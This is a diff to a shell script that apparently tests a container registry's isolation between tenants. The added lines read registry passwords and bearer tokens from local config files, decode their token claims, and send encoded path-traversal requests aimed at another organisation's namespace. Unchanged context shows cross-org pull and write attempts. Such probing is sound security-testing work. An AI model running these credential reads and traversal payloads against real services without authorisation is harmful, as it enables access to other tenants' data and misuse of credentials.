@@ -34,6 +34,23 @@ pw() { python3 -c 'import json;print(json.load(open("/tmp/nsc/.docker/config.jso
 PW=$(pw); T=$(python3 -c 'import json;print(json.load(open("/var/run/nsc/token.json"))["bearer_token"])' 2>/dev/null)
 BASIC=$(printf 'token:%s' "$PW" | base64 -w0)
 echo "pw_sha12=$(printf %s "$PW" | sha256sum | cut -c1-12)"
+echo "pw_equals_workload=$([ "$PW" = "$T" ] && echo yes || echo no)"
+echo "auth_hosts=$(python3 -c 'import json;print(",".join(sorted(json.load(open("/tmp/nsc/.docker/config.json"))["auths"].keys())))' 2>/dev/null)"
+echo "pw_claims=$(python3 - <<'PY'
+import json, base64
+pw = json.load(open('/tmp/nsc/.docker/config.json'))['auths']['nscr.io']['password']
+try:
+    parts = pw.split('.')
+    c = json.loads(base64.urlsafe_b64decode(parts[1] + '=' * (-len(parts[1]) % 4)))
+    keep = {k: c.get(k) for k in ('tenant_id','tenant_visible_name','scope','resource','iss','aud','sub','exp') if k in c}
+    print(json.dumps({k: (v if not isinstance(v, str) or len(v) < 200 else v[:80] + '...') for k, v in keep.items()}))
+except Exception as e:
+    print('pw_not_jwt_or_err', str(e)[:80])
+PY
+)"
+say "PROVIDER CLI: nsc registry list (own tenant only? read-only)"
+timeout 25 nsc registry list 2>&1 | head -25
+timeout 15 nsc registry describe --help 2>&1 | head -14
 
 say "B AUTH AT REGISTRY ROOT"
 req noauth_v2 "https://$HOST/v2/"
@@ -86,6 +103,21 @@ fi
 echo "-- docker pull of A image with B ambient credential"
 docker pull -q "$HOST/$A_NS/zz-canary:$A_TAG" >/tmp/xtpull.out 2>&1
 echo "B_pull_A_image_rc=$? out=$(tail -c 300 /tmp/xtpull.out | tr '\n' ' ')"
+
+say "CROSS-ORG PATH TRAVERSAL (raw, and with redirects followed; GET only)"
+for p in \
+  "/v2/$NS/../$A_NS/zz-canary/tags/list" \
+  "/v2/$NS/%2e%2e/$A_NS/zz-canary/tags/list" \
+  "/v2/$NS/%2e%2e%2f$A_NS%2fzz-canary%2ftags%2flist" \
+  "/v2/$NS%2f..%2f$A_NS%2fzz-canary%2ftags%2flist" \
+  "/v2/$NS/%252e%252e%252f$A_NS%252fzz-canary%252ftags%252flist" \
+  "/v2/$NS/zz-canary/../../../$A_NS/zz-canary/tags/list" ; do
+  for follow in "--no-location" "-L"; do
+    if [ "$follow" = "--no-location" ]; then FA=""; else FA="-L"; fi
+    curl -sS -m 15 --path-as-is $FA -o /tmp/r.body -D /tmp/rhdr -w '%{http_code}' -H "Authorization: Basic $BASIC" "https://$HOST$p" >/tmp/rcode
+    echo "[xtrav $p follow=${FA:-no}] code=$(cat /tmp/rcode) loc=$(grep -i '^location:' /tmp/rhdr | tr -d '\r' | head -1) body=$(head -c 160 /tmp/r.body | tr '\n' ' ')"
+  done
+done
 
 say "CROSS-ORG: B credential -> A namespace (canary write attempt: $CROSS_REPO)"
 docker tag zz-canary:local "$HOST/$A_NS/$CROSS_REPO:$TAG"
